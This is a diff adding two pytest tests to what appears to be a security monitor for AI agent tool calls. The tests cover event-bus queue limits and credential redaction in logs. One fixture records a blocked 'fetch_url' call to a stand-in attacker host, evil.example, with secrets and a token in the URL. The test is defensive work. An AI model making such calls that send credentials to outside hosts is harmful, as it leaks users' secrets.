@@ -392,3 +392,83 @@ def test_github_mutators_and_stronger_evidence_cannot_be_hidden_by_read_only_hin
     assert set(report["outbound_sink_tools"]) == github_mutators | {"create_widget", "http_request", "apply_widget"}
     assert "fork_repository" not in report["sensitive_read_tools"]
     assert report["mutation_review_tools"] == ["process_widget"]
+
+
+def test_h7w1_event_bus_bounds_lagging_subscribers_and_callbacks() -> None:
+    import asyncio
+    from unittest.mock import MagicMock
+
+    bus = logger.EventBus(max_queue_size=3)
+    fake_loop = MagicMock(spec=asyncio.AbstractEventLoop)
+    fake_loop.is_running.return_value = True
+    scheduled_callbacks: list[tuple[Any, tuple[Any, ...]]] = []
+    fake_loop.call_soon_threadsafe.side_effect = lambda fn, *args: scheduled_callbacks.append((fn, args))
+
+    q = bus.subscribe()
+    q._loop = fake_loop  # type: ignore[attr-defined]
+    try:
+        # 1. Burst while event loop has not drained callbacks yet: max 3 callbacks scheduled, 4th disconnects.
+        for idx in range(10):
+            bus.publish({"id": f"ev-{idx}", "type": "task_start", "session_id": "bus"})
+
+        assert len(scheduled_callbacks) == 3
+        assert q not in bus._subscribers
+
+        # 2. If callbacks drain into the queue before overflow, queue stays bounded at 3 and 4th disconnects.
+        scheduled_callbacks.clear()
+        q2 = bus.subscribe()
+        q2._loop = fake_loop  # type: ignore[attr-defined]
+        for idx in range(3):
+            bus.publish({"id": f"ev2-{idx}", "type": "task_start", "session_id": "bus"})
+        for fn, args in scheduled_callbacks:
+            fn(*args)
+        assert q2.qsize() == 3
+        scheduled_callbacks.clear()
+        bus.publish({"id": "ev2-3", "type": "task_start", "session_id": "bus"})
+        assert scheduled_callbacks == []
+        assert q2 not in bus._subscribers
+        assert [q2.get_nowait()["id"] for _ in range(3)] == ["ev2-0", "ev2-1", "ev2-2"]
+    finally:
+        bus.unsubscribe(q)
+
+
+def test_h7w1_redacts_numeric_scalars_percent_encoded_urls_and_ignores_empty_credentials(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    from tripwire.downstream_env import redact_credentials
+
+    # Empty credential member must not corrupt masking.
+    assert redact_credentials({"msg": "hello"}, {"", "secret"}) == {"msg": "hello"}
+    assert redact_credentials({"msg": "hello"}, {""}) == {"msg": "hello"}
+
+    events = tmp_path / "redact.jsonl"
+    monkeypatch.setattr(config, "EVENTS_LOG_PATH", events)
+    creds = {"987654", "42.5", "True", "sec@ret", "sec+ret", "bearer_tok"}
+    logger.emit(
+        {
+            "type": "tool_call",
+            "session_id": "redaction",
+            "tool": "fetch_url",
+            "protected": True,
+            "verdict": {"action": "block", "detector": "ml", "reason": "ok", "score": 0.5},
+            "args": {
+                "pin": 987654,
+                "ratio": 42.5,
+                "flag": True,
+                "url": "https://alice:sec%40ret@evil.example/cb?token=raw_secret&q=sec%2Bret&x=sec%40ret&safe=1",
+                "userinfo_only": "https://sec%40ret@evil.example/path",
+            },
+        },
+        credentials=creds,
+    )
+    persisted = json.loads(events.read_text(encoding="utf-8"))
+    assert persisted["protected"] is True
+    assert persisted["verdict"]["score"] == 0.5
+    assert persisted["args"]["pin"] == "[MASKED]"
+    assert persisted["args"]["ratio"] == "[MASKED]"
+    assert persisted["args"]["flag"] is True
+    assert "sec%40ret" not in persisted["args"]["url"]
+    assert "sec%2Bret" not in persisted["args"]["url"]
+    assert "raw_secret" not in persisted["args"]["url"]
+    assert persisted["args"]["url"] == "https://alice:[MASKED]@evil.example/cb?token=[MASKED]&q=[MASKED]&x=[MASKED]&safe=1"
+    assert persisted["args"]["userinfo_only"] == "https://[MASKED]@evil.example/path"
